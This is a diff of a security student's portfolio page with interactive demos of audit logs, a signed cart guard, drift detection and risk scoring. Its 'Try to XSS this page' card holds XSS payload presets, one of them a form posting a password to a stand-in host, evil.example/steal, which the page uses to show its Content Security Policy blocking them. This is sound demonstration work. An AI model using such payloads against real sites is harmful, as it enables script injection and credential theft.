       <div class="tabpanel" role="tabpanel" id="pg-p5" aria-labelledby="pg-t5" hidden>
         <ul class="lessons">
-          <li>Defaults are policy. Make the safe path the one that needs no configuration.</li>
+          <li>Defaults are policy. The safe path should be the one that needs no configuration.</li>
           <li>A hash chain detects edits. An anchor outside the attacker's reach proves them.</li>
           <li>Map controls to the regulations your users actually answer to.</li>
         </ul>
       </div>
-      <footer class="case-foot">
-        <a class="btn btn-sm" href="https://github.com/46kunal/cloud-compliance-guard" target="_blank" rel="noopener noreferrer">Repo ↗</a>
-        <a class="btn btn-sm btn-gold deep" href="#lab" data-lab="lab-t1">Tamper with the log ↓</a>
-      </footer>
-    </article>
+    </div>
+  </article>
 
-    <!-- VFM -->
-    <article class="case panel reveal" id="case-vfm">
-      <header class="case-head">
-        <div class="case-meta mono">
-          <span class="case-id">IR-2026-013</span>
-          <span class="pill pill-pass">shipped</span>
-          <span class="muted">Nov 2026 · team of 4</span>
-        </div>
-        <h3>Self-calibrating virtual flow meter <span class="sub">Pump flow estimation with no flow sensor</span></h3>
-        <ul class="tags mono"><li>Python</li><li>NumPy</li><li>C++</li><li>ESP32</li><li>Kalman</li><li>CUSUM</li><li>RLS</li></ul>
-      </header>
-      <div class="tabs mono" role="tablist" aria-label="Flow meter report sections">
+  <!-- VFM -->
+  <article class="case" id="case-vfm">
+    <aside class="case-meta mono">
+      <p class="case-id">IR-2026-013</p>
+      <dl>
+        <dt>Shipped</dt><dd>Nov 2026</dd>
+        <dt>Team</dt><dd>4</dd>
+        <dt>Stack</dt><dd>Python, NumPy, C++, ESP32</dd>
+        <dt>HEAD</dt><dd><a href="https://github.com/46kunal/vfm-pump" target="_blank" rel="noopener noreferrer">vfm-pump@8add927</a></dd>
+      </dl>
+      <p class="case-links"><a class="deep" href="#lab" data-lab="lab-t3">Wear out the pump</a></p>
+    </aside>
+    <div class="case-body">
+      <h3>Self-calibrating flow meter <span class="sub">Pump flow without a flow sensor, and a model that notices when it's wrong</span></h3>
+      <div class="tabs" role="tablist" aria-label="Flow meter report">
         <button role="tab" type="button" id="vf-t1" aria-controls="vf-p1" aria-selected="true">Summary</button>
         <button role="tab" type="button" id="vf-t2" aria-controls="vf-p2" aria-selected="false" tabindex="-1">Findings</button>
         <button role="tab" type="button" id="vf-t3" aria-controls="vf-p3" aria-selected="false" tabindex="-1">Architecture</button>
-        <button role="tab" type="button" id="vf-t4" aria-controls="vf-p4" aria-selected="false" tabindex="-1">Remediation</button>
+        <button role="tab" type="button" id="vf-t4" aria-controls="vf-p4" aria-selected="false" tabindex="-1">Fix</button>
         <button role="tab" type="button" id="vf-t5" aria-controls="vf-p5" aria-selected="false" tabindex="-1">Lessons</button>
       </div>
       <div class="tabpanel" role="tabpanel" id="vf-p1" aria-labelledby="vf-t1">
-        <p>Estimates pump flow <strong>without a flow sensor</strong>, notices when the pump wears, and recalibrates itself. Interlocks, an audit trail and rollback make sure a bad model never goes live. Safety engineering and security engineering use the same tools.</p>
+        <p>Estimates a pump's flow from voltage, current and temperature, with no flow sensor. When the pump wears, it detects the drift and refits its own model. Interlocks, an audit trail and rollback keep a bad model from going live.</p>
       </div>
       <div class="tabpanel" role="tabpanel" id="vf-p2" aria-labelledby="vf-t2" hidden>
         <ul class="findings">
-          <li><span class="pill pill-high mono">HIGH</span> Pumps wear. A fixed model drifts silently and keeps reporting confident wrong numbers.</li>
-          <li><span class="pill pill-high mono">HIGH</span> A self-learning system can learn from bad data, so calibration needs a way to unlearn.</li>
-          <li><span class="pill pill-med mono">MED</span> Edge firmware and the reference model can quietly diverge.</li>
-          <li><span class="pill pill-med mono">MED</span> Telemetry consumers break when field shapes change.</li>
+          <li><span class="sev sev-high">high</span> Pumps wear. A fixed model drifts silently and keeps reporting confident wrong numbers.</li>
+          <li><span class="sev sev-high">high</span> A self-learning system can learn from bad data, so calibration needs a way to unlearn.</li>
+          <li><span class="sev">medium</span> Edge firmware and the reference model can quietly diverge.</li>
+          <li><span class="sev">medium</span> Telemetry consumers break when field shapes change.</li>
         </ul>
       </div>
       <div class="tabpanel" role="tabpanel" id="vf-p3" aria-labelledby="vf-t3" hidden>
         <ol class="pipeline mono">
-          <li>ESP32 sensors<br><small>V · A · temp · load</small></li><li>Affinity laws</li><li>Head + power curves</li><li class="hl">Kalman fusion<br><small>10 Hz fast loop</small></li><li class="hl">CUSUM drift</li><li class="hl">RLS refit<br><small>excitation-gated</small></li><li>Candidate checks → live / rollback</li>
+          <li>ESP32 sensors<small>V, A, temp, load</small></li><li>Affinity laws</li><li>Head and power curves</li><li class="hl">Kalman fusion<small>10 Hz fast loop</small></li><li class="hl">CUSUM drift</li><li class="hl">RLS refit<small>excitation-gated</small></li><li>Candidate checks, then live or rollback</li>
         </ol>
       </div>
       <div class="tabpanel" role="tabpanel" id="vf-p4" aria-labelledby="vf-t4" hidden>
         <ul class="fixes">
-          <li><strong>Fast loop (10 Hz).</strong> Normalises head with the affinity laws, solves the quadratic head and power curves on their valid branches, and fuses both estimates with a Kalman filter.</li>
+          <li><strong>Fast loop at 10 Hz.</strong> Normalises head with the affinity laws, solves the quadratic head and power curves on their valid branches, and fuses both estimates with a Kalman filter.</li>
           <li><strong>Slow self-calibration.</strong> A two-sided CUSUM detects drift. Recursive least squares refits the pump curve behind an excitation gate, with exact sample unlearning (downdate, replay, rollback) and candidate checks before a new model goes live.</li>
           <li><strong>Edge and safety.</strong> A supervisor state machine with interlocks and an audit trail. The ESP32 C++ estimator is tested for parity against the Python reference, and telemetry follows a JSON-schema contract.</li>
         </ul>
       </div>
       <div class="tabpanel" role="tabpanel" id="vf-p5" aria-labelledby="vf-t5" hidden>
         <ul class="lessons">
-          <li>Interlocks, audit trails and rollback serve safety and security equally.</li>
+          <li>Interlocks, audit trails and rollback are the same tools in safety and in security.</li>
           <li>Label simulated data as simulated. A passing simulation is not evidence of real accuracy.</li>
-          <li>Parity tests between firmware and reference code catch the bugs that unit tests miss.</li>
+          <li>Parity tests between firmware and reference code catch bugs that unit tests miss.</li>
         </ul>
       </div>
-      <footer class="case-foot">
-        <a class="btn btn-sm" href="https://github.com/46kunal/vfm-pump" target="_blank" rel="noopener noreferrer">Repo ↗</a>
-        <a class="btn btn-sm btn-gold deep" href="#lab" data-lab="lab-t3">Wear out the pump ↓</a>
-      </footer>
-    </article>
-  </div>
+    </div>
+  </article>
 
-  <div class="also reveal">
-    <p class="eyebrow mono">Also built</p>
-    <ul class="also-list">
-      <li><strong>ThreatSense-AI</strong> <span class="mono muted">YOLOv8 · ByteTrack</span> 2nd place at HackArena 2025.</li>
-      <li><strong>AegisIR</strong> <span class="mono muted">Isolation Forest · MITRE ATT&amp;CK · offline LLM</span> Detects anomalies in auth, endpoint and network logs and drafts response playbooks. <a href="https://github.com/46kunal/Incident-response-Aegisir" target="_blank" rel="noopener noreferrer">repo ↗</a></li>
-      <li><strong>Secure Exam Monitoring</strong> <span class="mono muted">computer vision</span></li>
-      <li><strong>Smart Home Assistant</strong> <span class="mono muted">ESP32 · MQTT</span></li>
-      <li><strong>SkillBridge</strong> <span class="mono muted">TECH HORIZON 2.0</span> Matches local businesses' problems with student teams. <a href="https://github.com/46kunal/SkillBridge" target="_blank" rel="noopener noreferrer">repo ↗</a></li>
-    </ul>
+  <div class="also">
+    <h3>Also built</h3>
+    <dl class="also-list">
+      <dt>ThreatSense-AI</dt><dd>Video threat detection with YOLOv8 and ByteTrack. 2nd place at HackArena 2025.</dd>
+      <dt><a href="https://github.com/46kunal/Incident-response-Aegisir" target="_blank" rel="noopener noreferrer">AegisIR</a></dt><dd>Finds anomalies in auth, endpoint and network logs with Isolation Forest, maps them to MITRE ATT&amp;CK and drafts response playbooks with an offline LLM.</dd>
+      <dt>Secure Exam Monitoring</dt><dd>Computer vision proctoring.</dd>
+      <dt>Smart Home Assistant</dt><dd>ESP32 and MQTT.</dd>
+      <dt><a href="https://github.com/46kunal/SkillBridge" target="_blank" rel="noopener noreferrer">SkillBridge</a></dt><dd>Matches local businesses' problems with student teams. Built at TECH HORIZON 2.0.</dd>
+    </dl>
   </div>
 </section>
 
 <!-- ============ LAB ============ -->
 <section class="section deep" id="lab">
   <header class="sec-head">
-    <p class="eyebrow mono">02 · The lab</p>
-    <h2>Four demos you can try</h2>
-    <p class="lede">Each one runs the same logic as the real project, in your browser. Edit the inputs and try to get something past the checks.</p>
+    <h2>The lab</h2>
+    <p class="lede">Each demo runs the same logic as the real project, in your browser. Change the inputs and try to get something past the checks.</p>
   </header>
 
-  <div class="panel lab">
-    <div class="tabs lab-tabs mono" role="tablist" aria-label="Lab demos">
-      <button role="tab" type="button" id="lab-t1" aria-controls="lab-p1" aria-selected="true">01 Tamper the log</button>
-      <button role="tab" type="button" id="lab-t2" aria-controls="lab-p2" aria-selected="false" tabindex="-1">02 Cart guard</button>
-      <button role="tab" type="button" id="lab-t3" aria-controls="lab-p3" aria-selected="false" tabindex="-1">03 Drift detector</button>
-      <button role="tab" type="button" id="lab-t4" aria-controls="lab-p4" aria-selected="false" tabindex="-1">04 Risk score</button>
+  <div class="lab">
+    <div class="tabs lab-tabs" role="tablist" aria-label="Lab demos">
+      <button role="tab" type="button" id="lab-t1" aria-controls="lab-p1" aria-selected="true">Tamper with a log</button>
+      <button role="tab" type="button" id="lab-t2" aria-controls="lab-p2" aria-selected="false" tabindex="-1">Cart guard</button>
+      <button role="tab" type="button" id="lab-t3" aria-controls="lab-p3" aria-selected="false" tabindex="-1">Drift detector</button>
+      <button role="tab" type="button" id="lab-t4" aria-controls="lab-p4" aria-selected="false" tabindex="-1">Risk score</button>
     </div>
 
     <!-- 01 hash chain -->
     <div class="tabpanel lab-panel" role="tabpanel" id="lab-p1" aria-labelledby="lab-t1">
       <div class="lab-intro">
         <div>
-          <h3>Tamper-evident audit log <span class="sub">from PolicyGuard</span></h3>
-          <p>Each entry's hash covers its own contents and the previous hash, so editing any field breaks the chain from that point on. Try it: change a value below. Then play the attacker and recompute every hash to cover your tracks.</p>
+          <h3>Tamper-evident audit log <span class="sub">PolicyGuard</span></h3>
+          <p>Each entry's hash covers its own fields and the previous hash, so editing anything breaks the chain from that point on. Change a value below. Then recompute every hash as an attacker would, and see what still catches it.</p>
         </div>
         <div class="lab-actions">
-          <button class="btn btn-sm btn-danger" type="button" id="hc-attack">Attacker: recompute all hashes</button>
+          <button class="btn btn-sm btn-danger" type="button" id="hc-attack">Recompute all hashes</button>
           <button class="btn btn-sm" type="button" id="hc-reset">Reset</button>
         </div>
       </div>
@@ -431,10 +392,10 @@
         <aside class="hc-side">
           <div class="hc-verdict" id="hc-verdict" role="status"></div>
           <div class="anchor" id="hc-anchor"></div>
-          <pre class="code"><code># same formula as lambdas/audit_logger/hash_chain.py
-entry_hash = SHA-256(
+          <pre class="code"><code># lambdas/audit_logger/hash_chain.py
+entry_hash = sha256(
   json.dumps(entry, sort_keys=True)
-  + previous_hash)          # first = "GENESIS"</code></pre>
+  + previous_hash)   # first is "GENESIS"</code></pre>
         </aside>
       </div>
     </div>
@@ -443,13 +404,13 @@ entry_hash = SHA-256(
     <div class="tabpanel lab-panel" role="tabpanel" id="lab-p2" aria-labelledby="lab-t2" hidden>
       <div class="lab-intro">
         <div>
-          <h3>Signed mandate + deterministic cart guard <span class="sub">from MandatePay</span></h3>
-          <p>The buyer signs their limits with a real Ed25519 key generated in your browser. The guard checks every cart against the <em>signed</em> mandate. An AI reviewer gives its opinion too, but it has no vote.</p>
+          <h3>Signed mandate and cart guard <span class="sub">MandatePay</span></h3>
+          <p>The buyer signs their limits with an Ed25519 key generated in this tab. The guard checks each cart against the signed mandate, not the form. A language model reviews the cart too, but its opinion can't change the result.</p>
         </div>
       </div>
       <div class="cg-grid">
         <form class="cg-col" id="cg-mandate" novalidate>
-          <h4 class="mono">1 · Buyer mandate</h4>
+          <h4>Buyer mandate</h4>
           <label>Budget (₹)<input type="number" name="budget" min="0" step="1" value="6000"></label>
           <label>Item
             <select name="item">
@@ -461,23 +422,23 @@ entry_hash = SHA-256(
           <label>Size <input type="text" name="size" value="UK 9" autocomplete="off"></label>
           <label>Deliver by <input type="date" name="deadline"></label>
           <div class="row">
-            <button class="btn btn-sm btn-gold" type="submit">Sign mandate</button>
-            <button class="btn btn-sm btn-danger" type="button" id="cg-tamper">Tamper with token</button>
+            <button class="btn btn-sm btn-primary" type="submit">Sign mandate</button>
+            <button class="btn btn-sm btn-danger" type="button" id="cg-tamper">Edit the signed token</button>
           </div>
-          <p class="cg-dirty mono" id="cg-dirty" hidden>Form has unsigned changes. The guard still uses the signed token.</p>
+          <p class="cg-dirty mono" id="cg-dirty" hidden>Unsigned changes. The guard still uses the signed token</p>
           <div class="jws mono" id="cg-jws" aria-label="Signed mandate token"></div>
           <p class="muted small mono" id="cg-alg"></p>
         </form>
 
         <form class="cg-col" id="cg-cart" novalidate>
-          <h4 class="mono">2 · Cart proposed by the agent</h4>
+          <h4>Cart from the agent</h4>
           <div class="presets" role="group" aria-label="Cart presets">
             <button type="button" class="chip" data-preset="honest">Honest</button>
             <button type="button" class="chip" data-preset="over">Over budget</button>
             <button type="button" class="chip" data-preset="size">Wrong size</button>
             <button type="button" class="chip" data-preset="vague">Vague listing</button>
             <button type="button" class="chip" data-preset="merchant">New merchant</button>
-            <button type="button" class="chip chip-danger" data-preset="inject">Prompt injection</button>
+            <button type="button" class="chip" data-preset="inject">Prompt injection</button>
           </div>
           <label>Merchant
             <select name="merchant">
@@ -504,14 +465,14 @@ entry_hash = SHA-256(
         </form>
 
         <div class="cg-col cg-result">
-          <h4 class="mono">3 · Guard decision</h4>
+          <h4>Guard decision</h4>
           <table class="rules mono">
             <thead><tr><th scope="col">Rule</th><th scope="col">Result</th></tr></thead>
             <tbody id="cg-rules"></tbody>
           </table>
           <div class="llm" id="cg-llm"></div>
           <div class="verdict" id="cg-verdict" role="status"></div>
-          <button class="btn btn-gold btn-block" type="button" id="cg-approve" disabled>Approve &amp; pay</button>
+          <button class="btn btn-primary btn-block" type="button" id="cg-approve" disabled>Approve and pay</button>
           <p class="muted small mono" id="cg-after" aria-live="polite"></p>
         </div>
       </div>
@@ -521,17 +482,17 @@ entry_hash = SHA-256(
     <div class="tabpanel lab-panel" role="tabpanel" id="lab-p3" aria-labelledby="lab-t3" hidden>
       <div class="lab-intro">
         <div>
-          <h3>Drift detection with two-sided CUSUM <span class="sub">from the virtual flow meter</span></h3>
-          <p>The estimator's normalised residuals should hover around zero. When the pump wears, they slowly drift. CUSUM adds up small, consistent deviations until they cross a threshold, then triggers recalibration. Drag the wear slider and watch when it fires.</p>
+          <h3>Drift detection with two-sided CUSUM <span class="sub">Flow meter</span></h3>
+          <p>The estimator's normalised residuals should sit around zero. When the pump wears, they drift slowly. CUSUM adds up small, consistent deviations until they cross a threshold, then starts a recalibration. Move the wear slider and watch when it fires.</p>
         </div>
         <div class="lab-actions">
-          <button class="btn btn-sm btn-gold" type="button" id="cu-play">▶ Replay at 10 Hz</button>
+          <button class="btn btn-sm btn-primary" type="button" id="cu-play">Replay at 10 Hz</button>
           <button class="btn btn-sm" type="button" id="cu-seed">New noise</button>
         </div>
       </div>
       <div class="cu-grid">
         <div class="cu-controls">
-          <label class="slider">Pump wear <output id="cu-wear-o" class="mono">60%</output>
+          <label class="slider"><span>Pump wear</span> <output id="cu-wear-o" class="mono">60%</output>
             <input type="range" id="cu-wear" min="0" max="100" step="1" value="60"></label>
           <label class="slider"><span>Slack <span class="mono">k</span></span> <output id="cu-k-o" class="mono">0.50</output>
             <input type="range" id="cu-k" min="0.1" max="1.5" step="0.05" value="0.5"></label>
@@ -546,7 +507,7 @@ entry_hash = SHA-256(
           </ol>
         </div>
       </div>
-      <pre class="code"><code># vfm/slowloop.py · Cusum.update(z)
+      <pre class="code"><code># vfm/slowloop.py, Cusum.update(z)
 sp = max(0, sp + z - k)      # drift up
 sm = max(0, sm - z - k)      # drift down
 alarm = +1 if sp &gt; h else -1 if sm &gt; h else alarm</code></pre>
@@ -556,20 +517,20 @@ alarm = +1 if sp &gt; h else -1 if sm &gt; h else alarm</code></pre>
     <div class="tabpanel lab-panel" role="tabpanel" id="lab-p4" aria-labelledby="lab-t4" hidden>
       <div class="lab-intro">
         <div>
-          <h3>Contextual risk score <span class="sub">from Aegis V2's risk engine</span></h3>
-          <p>The same CVE matters more on an exposed, critical asset that attackers are actively exploiting. This is Aegis's real formula. Move the inputs, or load a preset.</p>
+          <h3>Contextual risk score <span class="sub">Aegis V2</span></h3>
+          <p>The same CVE matters more on an exposed, critical asset that attackers are actively exploiting. This is the formula from Aegis's risk engine. Change the inputs or load an example.</p>
         </div>
-        <div class="presets" role="group" aria-label="Risk presets">
+        <div class="presets" role="group" aria-label="Risk examples">
           <button type="button" class="chip" data-risk="log4shell">Log4Shell on a public app</button>
-          <button type="button" class="chip" data-risk="lab">Same CVE, isolated lab box</button>
+          <button type="button" class="chip" data-risk="lab">Same CVE on an isolated lab box</button>
           <button type="button" class="chip" data-risk="dc">Medium bug on a domain controller</button>
         </div>
       </div>
       <div class="rk-grid">
         <form class="rk-inputs" id="rk-form" novalidate>
-          <label class="slider">CVSS base <output class="mono" id="rk-cvss-o">9.8</output><input type="range" name="cvss" min="0" max="10" step="0.1" value="9.8"></label>
-          <label class="slider">EPSS (exploit probability, 30 days) <output class="mono" id="rk-epss-o">0.50</output><input type="range" name="epss" min="0" max="1" step="0.01" value="0.5"></label>
-          <label class="check"><input type="checkbox" name="kev"> In CISA KEV (actively exploited)</label>
+          <label class="slider"><span>CVSS base</span> <output class="mono" id="rk-cvss-o">9.8</output><input type="range" name="cvss" min="0" max="10" step="0.1" value="9.8"></label>
+          <label class="slider"><span>EPSS, chance of exploitation in 30 days</span> <output class="mono" id="rk-epss-o">0.50</output><input type="range" name="epss" min="0" max="1" step="0.01" value="0.5"></label>
+          <label class="check"><input type="checkbox" name="kev"> Listed in CISA KEV (exploited in the wild)</label>
           <div class="row2">
             <label>Asset criticality
               <select name="crit"><option value="critical">critical ×2.0</option><option value="high" selected>high ×1.5</option><option value="medium">medium ×1.0</option><option value="low">low ×0.7</option></select>
@@ -593,18 +554,17 @@ alarm = +1 if sp &gt; h else -1 if sm &gt; h else alarm</code></pre>
 <!-- ============ MAP ============ -->
 <section class="section deep" id="map">
   <header class="sec-head">
-    <p class="eyebrow mono">03 · Attack-path map</p>
-    <h2>Click a node to see its blast radius</h2>
-    <p class="lede">The engine behind Aegis runs here on two graphs: my skills and projects, and a small lab network with real risk scores. Selecting a node runs BFS from it. On the lab network it also ranks attack chains of up to 5 hops into critical assets.</p>
+    <h2>Attack-path map</h2>
+    <p class="lede">Aegis's graph logic on two graphs: my skills and projects, and a small lab network with real risk scores. Click a node to run a breadth-first search from it. On the lab network it also ranks attack chains of up to 5 hops into critical assets.</p>
   </header>
-  <div class="panel map">
+  <div class="map">
     <div class="map-bar">
-      <div class="seg mono" role="radiogroup" aria-label="Graph">
-        <button type="button" role="radio" aria-checked="true" data-graph="skills">Skills ↔ projects</button>
-        <button type="button" role="radio" aria-checked="false" data-graph="aegis">Aegis lab network</button>
+      <div class="seg" role="radiogroup" aria-label="Graph">
+        <button type="button" role="radio" aria-checked="true" data-graph="skills">Skills and projects</button>
+        <button type="button" role="radio" aria-checked="false" data-graph="aegis">Lab network</button>
       </div>
       <ul class="legend mono" aria-hidden="true">
-        <li><i class="h0"></i>origin</li><li><i class="h1"></i>1 hop</li><li><i class="h2"></i>2 hops</li><li><i class="h3"></i>3+ hops</li>
+        <li><i class="h0"></i>selected</li><li><i class="h1"></i>1 hop</li><li><i class="h2"></i>2 hops</li><li><i class="h3"></i>3 or more</li>
       </ul>
     </div>
     <div class="map-grid">
@@ -617,51 +577,50 @@ alarm = +1 if sp &gt; h else -1 if sm &gt; h else alarm</code></pre>
 <!-- ============ RECORD ============ -->
 <section class="section" id="record">
   <header class="sec-head">
-    <p class="eyebrow mono">04 · Record</p>
-    <h2>Experience, education and recognition</h2>
+    <h2>Record</h2>
   </header>
   <div class="record-grid">
-    <ol class="timeline reveal">
+    <ol class="timeline">
       <li>
-        <p class="tl-date mono">Oct 2026 → present</p>
-        <h3>Intern · SCOI Technologies</h3>
-        <p>AI and IoT product engineering at a firm building AI-powered platforms and connected-hardware systems.</p>
+        <p class="tl-date mono">Oct 2026 to now</p>
+        <h3>Intern, SCOI Technologies</h3>
+        <p>AI and IoT product engineering at a firm building AI platforms and connected hardware.</p>
       </li>
       <li>
-        <p class="tl-date mono">Sep 2025 – Jun 2026</p>
-        <h3>Technical Co-ordinator · Student Council, VIT Pune</h3>
+        <p class="tl-date mono">Sep 2025 to Jun 2026</p>
+        <h3>Technical Co-ordinator, Student Council, VIT Pune</h3>
         <p>Led 15+ volunteers for technical and cultural fests. Ran a 24-hour hackathon end to end: registrations, judging and participants.</p>
       </li>
       <li>
-        <p class="tl-date mono">Dec 2024 – Aug 2025</p>
-        <h3>Technical Volunteer · EPEC, VIT Pune</h3>
+        <p class="tl-date mono">Dec 2024 to Aug 2025</p>
+        <h3>Technical Volunteer, EPEC, VIT Pune</h3>
         <p>Planned technical fest events and supported a 24-hour hackathon with venue setup, registrations and participant support.</p>
       </li>
       <li>
-        <p class="tl-date mono">Expected Jun 2028</p>
-        <h3>B.Tech, Computer Science · Vishwakarma Institute of Technology</h3>
-        <p>CGPA 8.5 / 10.</p>
+        <p class="tl-date mono">Graduating Jun 2028</p>
+        <h3>B.Tech Computer Science, Vishwakarma Institute of Technology</h3>
+        <p>CGPA 8.5 out of 10.</p>
       </li>
     </ol>
     <div class="record-side">
-      <div class="panel cert reveal">
-        <p class="eyebrow mono">Patent · granted</p>
-        <h3>IoT system for integrated health, safety and wellness monitoring in smart homes</h3>
-        <p class="mono small">South Africa No. 2026/02024 · granted 28 Oct 2026<br>First-named of 7 inventors · patentee VIT Pune</p>
+      <div class="cert">
+        <h3>Patent</h3>
+        <p>IoT system for integrated health, safety and wellness monitoring in smart homes.</p>
+        <p class="mono small muted">South Africa 2026/02024, granted 28 Oct 2026. First-named of 7 inventors. Patentee VIT Pune.</p>
       </div>
-      <div class="panel cert reveal">
-        <p class="eyebrow mono">Certifications</p>
+      <div class="cert">
+        <h3>Certifications</h3>
         <ul class="plain">
           <li>Google Cybersecurity Professional Certificate</li>
           <li>Cisco CCNA (2×)</li>
           <li>ISC2 Student Member</li>
         </ul>
       </div>
-      <div class="panel cert reveal">
-        <p class="eyebrow mono">Hackathons</p>
+      <div class="cert">
+        <h3>Hackathons</h3>
         <ul class="plain">
-          <li><strong>2nd place</strong>, HackArena 2025 (30+ teams)</li>
-          <li>SIH · HackCrypt · Project Morpheus · TECH HORIZON 2.0 (national) · PayPal AI Hackathon</li>
+          <li>2nd place, HackArena 2025, 30+ teams</li>
+          <li>SIH, HackCrypt, Project Morpheus, TECH HORIZON 2.0 (national), PayPal AI Hackathon</li>
         </ul>
       </div>
     </div>
@@ -671,102 +630,95 @@ alarm = +1 if sp &gt; h else -1 if sm &gt; h else alarm</code></pre>
 <!-- ============ POSTURE ============ -->
 <section class="section" id="posture">
   <header class="sec-head">
-    <p class="eyebrow mono">05 · Site security posture</p>
-    <h2>This page is part of the portfolio</h2>
-    <p class="lede">No trackers, no cookies, no third-party scripts. Every check below runs live in your browser.</p>
+    <h2>How this site is secured</h2>
+    <p class="lede">No trackers, cookies or third-party scripts. The checks below run in your browser against this page.</p>
   </header>
   <div class="posture-grid">
 
-    <div class="panel pcard" id="headers-card">
+    <div class="pcard" id="headers-card">
       <div class="pcard-head">
-        <h3>Header self-audit</h3>
-        <div class="grade mono" id="hdr-grade" aria-live="polite">…</div>
+        <h3>Response headers</h3>
+        <span class="grade mono" id="hdr-grade" aria-live="polite">-</span>
       </div>
-      <p class="small">Your browser just fetched this page again and read the response headers itself.</p>
+      <p class="small">Your browser requested this page again and read the headers that came back.</p>
       <ul class="checks mono" id="hdr-list"></ul>
       <p class="small muted" id="hdr-note"></p>
     </div>
 
-    <div class="panel pcard" id="verify-cv">
+    <div class="pcard" id="verify-cv">
       <div class="pcard-head">
-        <h3>Signed CV</h3>
-        <span class="pill pill-info mono">Ed25519</span>
+        <h3>Check a copy of my CV</h3>
       </div>
-      <p class="small">My CV is signed with an Ed25519 key, the same scheme MandatePay uses for mandates. Check it here, or drop in a copy someone sent you.</p>
-      <div class="row">
-        <button class="btn btn-sm btn-gold" type="button" id="cv-verify">Verify signature</button>
-        <button class="btn btn-sm btn-danger" type="button" id="cv-flip">Flip one byte &amp; retry</button>
-      </div>
-      <label class="drop mono" id="cv-drop">
+      <p class="small">The CV on this site is signed with an Ed25519 key, the same scheme MandatePay uses for mandates. If someone forwarded you a copy, drop it here to check it's the one I signed.</p>
+      <label class="drop" id="cv-drop">
         <input type="file" id="cv-file" accept="application/pdf,.pdf">
-        <span>Drop a PDF here, or click to choose one</span>
+        <span>Drop a PDF, or click to choose one</span>
       </label>
       <div class="cv-out mono" id="cv-out" role="status"></div>
       <details class="small">
-        <summary>Verify offline with OpenSSL</summary>
+        <summary>Verify with OpenSSL instead</summary>
         <pre class="code"><code>curl -O {origin}/cv/Kunal_Yawatkar_CV.pdf
 curl -O {origin}/cv/Kunal_Yawatkar_CV.pdf.sig
 curl -O {origin}/cv/signing-key.pem
 openssl pkeyutl -verify -pubin -inkey signing-key.pem \
   -rawin -in Kunal_Yawatkar_CV.pdf \
   -sigfile Kunal_Yawatkar_CV.pdf.sig</code></pre>
-        <p>Key fingerprint (SHA-256 of the raw public key): <code class="fp" data-fp>loading…</code>. The same fingerprint is on my GitHub profile, so you can check the key through a second channel.</p>
+        <p>Key fingerprint, SHA-256 of the raw public key: <code class="fp" data-fp>-</code>. The same fingerprint is on my GitHub profile, so you can confirm the key from a second place.</p>
       </details>
     </div>
 
-    <div class="panel pcard pcard-wide" id="xss-card">
+    <div class="pcard pcard-wide" id="xss-card">
       <div class="pcard-head">
-        <h3>Try to XSS me</h3>
-        <span class="pill pill-crit mono">live CSP</span>
+        <h3>Try to XSS this page</h3>
       </div>
-      <p class="small">Whatever you type is inserted into this page with <code>innerHTML</code>, on purpose. The Content Security Policy is what stops it. Every blocked attempt below is a real <code>securitypolicyviolation</code> event from your browser. Only you see this, and nothing is stored or sent.</p>
-      <div class="presets" role="group" aria-label="Payload presets">
+      <p class="small">Whatever you type goes into the page with <code>innerHTML</code>, on purpose. The Content Security Policy is what stops it. Each blocked attempt below is a real <code>securitypolicyviolation</code> event from your browser. Nothing is stored or sent.</p>
+      <div class="presets" role="group" aria-label="Payload examples">
         <button type="button" class="chip" data-xss="&lt;img src=x onerror=&quot;alert('xss')&quot;&gt;">img onerror</button>
         <button type="button" class="chip" data-xss="&lt;a href=&quot;javascript:alert(document.domain)&quot;&gt;click me&lt;/a&gt;">javascript: link</button>
         <button type="button" class="chip" data-xss="&lt;style&gt;body{background:#f00}&lt;/style&gt;&lt;p&gt;red page?&lt;/p&gt;">inline style</button>
         <button type="button" class="chip" data-xss="&lt;img src=&quot;https://tracker.example/pixel.gif&quot;&gt;">tracking pixel</button>
         <button type="button" class="chip" data-xss="&lt;iframe src=&quot;https://example.com&quot;&gt;&lt;/iframe&gt;">iframe</button>
-        <button type="button" class="chip" data-xss="&lt;form action=&quot;https://evil.example/steal&quot;&gt;&lt;input name=pw value=hunter2&gt;&lt;button&gt;submit&lt;/button&gt;&lt;/form&gt;">form exfil</button>
+        <button type="button" class="chip" data-xss="&lt;form action=&quot;https://evil.example/steal&quot;&gt;&lt;input name=pw value=hunter2&gt;&lt;button&gt;submit&lt;/button&gt;&lt;/form&gt;">form to another site</button>
       </div>
       <div class="xss-grid">
         <div>
-          <label class="mono small" for="xss-in">payload</label>
+          <label class="mono small" for="xss-in">Payload</label>
           <textarea id="xss-in" class="mono" rows="4" spellcheck="false">&lt;img src=x onerror="alert('xss')"&gt;</textarea>
-          <button class="btn btn-sm btn-danger" type="button" id="xss-go">Inject it</button>
-          <p class="mono small muted">rendered output:</p>
+          <button class="btn btn-sm btn-danger" type="button" id="xss-go">Insert it</button>
+          <p class="mono small muted">Rendered output</p>
           <div class="xss-out" id="xss-out"></div>
         </div>
         <div>
-          <p class="mono small">CSP violation reports <button class="linkish" type="button" id="xss-clear">clear</button></p>
+          <p class="mono small">Blocked by CSP <button class="linkish" type="button" id="xss-clear">Clear</button></p>
           <ol class="xss-log mono" id="xss-log" aria-live="polite"></ol>
         </div>
       </div>
     </div>
 
-    <div class="panel pcard pcard-wide">
+    <div class="pcard pcard-wide">
       <details>
-        <summary><h3 class="inline">Threat model of this website (STRIDE)</h3></summary>
+        <summary><h3 class="inline">Threat model for this site</h3></summary>
         <table class="tm">
           <thead><tr><th scope="col">Threat</th><th scope="col">Example</th><th scope="col">Control</th></tr></thead>
           <tbody>
             <tr><td class="mono">Spoofing</td><td>A fake copy of my CV goes around</td><td>Ed25519 signature, with the key fingerprint published in a second place</td></tr>
-            <tr><td class="mono">Tampering</td><td>Site content changed without my knowledge</td><td>Hash-chained build log with a digest of the site's files</td></tr>
+            <tr><td class="mono">Tampering</td><td>Site content changed without my knowledge</td><td>Hash-chained build log with a digest of every file</td></tr>
             <tr><td class="mono">Repudiation</td><td>"That change was never made"</td><td>Append-only build log, Git history</td></tr>
-            <tr><td class="mono">Info disclosure</td><td>The site leaks visitors' data</td><td>No cookies, analytics or third-party scripts. Strict Referrer-Policy</td></tr>
+            <tr><td class="mono">Information disclosure</td><td>The site leaks visitors' data</td><td>No cookies, analytics or third-party scripts. Strict Referrer-Policy</td></tr>
             <tr><td class="mono">Denial of service</td><td>Site taken offline</td><td>Static files on a CDN. No server or database to knock over</td></tr>
